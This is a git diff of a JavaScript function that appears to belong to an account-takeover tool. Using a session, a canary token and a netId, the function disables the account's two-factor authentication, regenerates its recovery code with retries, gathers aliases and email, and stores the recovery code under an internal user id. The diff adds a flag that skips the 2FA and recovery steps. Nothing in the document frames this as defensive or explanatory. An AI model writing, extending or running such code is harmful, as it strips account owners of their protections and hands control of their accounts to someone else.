@@ -7,7 +7,7 @@ const removepw = require("../../secure/removepw");
 const securityInformation = require("../../secure/securityInformation");
 const { normalizeEmail } = require("../../secure/aliasHelper");
 
-async function getsecuredata(axios, uid, apiCanary, obj) {
+async function getsecuredata(axios, uid, apiCanary, obj, options = {}) {
   let securedata = {
     aliases: [],
     email: null,
@@ -67,36 +67,40 @@ async function getsecuredata(axios, uid, apiCanary, obj) {
   }
 
   // BUG-06 FIX: Sequence stateful operations explicitly to prevent cookie/session races
-  // 1. Disable 2FA
-  try {
-    const tfadisabled = await disableTfa(axios, apiCanary);
-    if (tfadisabled) {
-      securedata.disabledtfa = true;
-      console.log("[GETSECUREDATA] Disabled TFA (if applicable)");
-    } else {
-      console.log(`[GETSECUREDATA] Couldn't disable 2FA!`);
-    }
-  } catch (tfaErr) {
-    console.error(`[GETSECUREDATA] Error disabling TFA:`, tfaErr.message);
-  }
-
-  // 2. Fetch/Regenerate Recovery Code
-  if (securityParameters?.netId) {
+  if (options?.skipRecoveryGeneration) {
+    securedata.disabledtfa = true;
+  } else {
+    // 1. Disable 2FA
     try {
-      let revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
-      if (!revcode) {
-        console.log(`Couldn't fetch the recovery code (1st attempt, trying for 2nd)`);
-        revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
+      const tfadisabled = await disableTfa(axios, apiCanary);
+      if (tfadisabled) {
+        securedata.disabledtfa = true;
+        console.log("[GETSECUREDATA] Disabled TFA (if applicable)");
+      } else {
+        console.log(`[GETSECUREDATA] Couldn't disable 2FA!`);
       }
-      if (!revcode) {
-        console.log(`Couldn't fetch the recovery code (2nd attempt, trying for 3rd)`);
-        revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
+    } catch (tfaErr) {
+      console.error(`[GETSECUREDATA] Error disabling TFA:`, tfaErr.message);
+    }
+
+    // 2. Fetch/Regenerate Recovery Code
+    if (securityParameters?.netId) {
+      try {
+        let revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
+        if (!revcode) {
+          console.log(`Couldn't fetch the recovery code (1st attempt, trying for 2nd)`);
+          revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
+        }
+        if (!revcode) {
+          console.log(`Couldn't fetch the recovery code (2nd attempt, trying for 3rd)`);
+          revcode = await recoveryCode(axios, securityParameters.netId, apiCanary, obj);
+        }
+        if (revcode) {
+          securedata.recovery = revcode;
+        }
+      } catch (revErr) {
+        console.error(`[GETSECUREDATA] Error generating recovery code:`, revErr.message);
       }
-      if (revcode) {
-        securedata.recovery = revcode;
-      }
-    } catch (revErr) {
-      console.error(`[GETSECUREDATA] Error generating recovery code:`, revErr.message);
     }
   }
 
@@ -126,10 +130,12 @@ async function getsecuredata(axios, uid, apiCanary, obj) {
     console.error(`[GETSECUREDATA] getAliases error:`, e.message);
   }
 
-  if (!securedata.recovery || securedata.recovery === "") {
-    console.log(`Couldn't get the recovery code!`);
-  } else {
-    await updateStatus(uid, "recoverycode", securedata.recovery);
+  if (!options?.skipRecoveryGeneration) {
+    if (!securedata.recovery || securedata.recovery === "") {
+      console.log(`Couldn't get the recovery code!`);
+    } else {
+      await updateStatus(uid, "recoverycode", securedata.recovery);
+    }
   }
 
   if (securedata.email) {
